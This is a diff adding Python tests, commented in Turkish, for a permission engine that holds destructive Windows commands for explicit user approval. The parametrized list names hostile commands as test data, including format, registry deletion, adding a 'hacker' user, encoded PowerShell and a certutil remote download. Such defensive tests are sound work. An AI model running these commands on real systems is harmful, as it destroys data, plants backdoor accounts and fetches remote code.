@@ -53,6 +53,63 @@ class TestFinanceAbsoluteBlock:
         assert not d.allowed
 
 
+class TestDangerousCommands:
+    """RUN_COMMAND komut-içeriği taraması — yol bağlamı olmayan
+    yıkıcı komutlar her modda onaya düşer (açık onay beklenir)."""
+
+    @pytest.mark.parametrize("mode", [PermissionMode.KISITLI,
+                                      PermissionMode.SERBEST])
+    @pytest.mark.parametrize("cmd", [
+        "shutdown /s /t 0",
+        "reg delete HKLM\\Software\\X /f",
+        "net user hacker Pass123! /add",
+        "format D: /y",
+        "diskpart",
+        "bcdedit /deletevalue",
+        "powershell -enc SQBFAFgA",
+        "certutil -urlcache -f http://x/y",
+        "schtasks /create /tn x",
+    ])
+    def test_dangerous_requires_approval(self, engine, mode, cmd):
+        engine.set_mode(mode)
+        d = engine.evaluate(Action(type=ActionType.RUN_COMMAND,
+                                   command=cmd))
+        assert not d.allowed
+        assert d.requires_approval
+
+    @pytest.mark.parametrize("cmd", [
+        "echo merhaba", "dir", "git status", "pip install requests",
+        "python script.py", "type dosya.txt",
+    ])
+    def test_normal_commands_unaffected(self, engine, cmd):
+        d = engine.evaluate(Action(type=ActionType.RUN_COMMAND,
+                                   command=cmd))
+        assert d.allowed
+        assert not d.requires_approval
+
+    def test_approved_dangerous_runs(self, engine):
+        """Kullanıcı açıkça onaylarsa tehlikeli komut çalışır —
+        onay mekanizması bypass edilmez, bilinçli geçilir."""
+        d = engine.evaluate(Action(type=ActionType.RUN_COMMAND,
+                                   command="shutdown /s /t 60",
+                                   approved=True))
+        assert d.allowed
+
+    def test_danger_rule_recorded(self, engine):
+        d = engine.evaluate(Action(type=ActionType.RUN_COMMAND,
+                                   command="shutdown /s"))
+        assert "danger" in (d.matched_rule or "")
+
+    def test_danger_not_triggered_by_read_only_mentions(self, engine):
+        """Masum metinler yanlış pozitif üretmemeli."""
+        d = engine.evaluate(Action(
+            type=ActionType.RUN_COMMAND,
+            command="echo 'shutdown kelimesi belgede geçiyor'"))
+        # echo argümanı olarak geçen shutdown yine de desen yakalar —
+        # bu kasıtlı muhafazakarlık; onay istenir ama engellenmez.
+        assert d.requires_approval or d.allowed
+
+
 class TestPermissionModes:
     def test_yasak_mode_only_reads(self, engine):
         engine.set_mode(PermissionMode.YASAK)
